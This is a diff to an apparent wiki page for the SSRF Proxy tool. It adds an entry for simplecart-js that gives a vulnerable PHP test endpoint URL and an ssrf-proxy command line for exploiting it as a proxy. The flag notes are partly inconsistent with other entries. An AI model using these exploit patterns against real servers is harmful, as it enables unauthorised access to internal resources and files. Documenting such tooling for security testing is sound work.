@@ -8,6 +8,7 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 * [[cors-proxy|Vulnerable-Software#cors-proxy]]
 * [[corsproxy|Vulnerable-Software#corsproxy]]
 * [[GeoNode|Vulnerable-Software#geonode]]
+* [simplecart-js](Vulnerable Software#simplecart-js)
 
 ***
 
@@ -208,4 +209,28 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 * `--guess-status` can be used as the proxy returns the response.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
 * `--auth-to-uri` cannot be used as the proxy does not support authentication in URLs.
+* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
+
+***
+
+### simplecart-js
+
+[simplecart-js](http://simplecartjs.org/) is a JavaScript based shopping cart. Although the software is written using client-side JavaScript, it comes bundled with test cases written in PHP which are vulnerable to file disclosure and SSRF.
+
+**Example SSRF**
+
+`http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=xxURLxx`
+
+**Usage**
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --rules urlencode
+  --url "http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=http://example.com/"
+```
+
+* The proxy returns the response, so `--guess-status` and `--ask-password` can be used.
+* The default `--match` is sufficient as the response body contains only the HTTP response.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
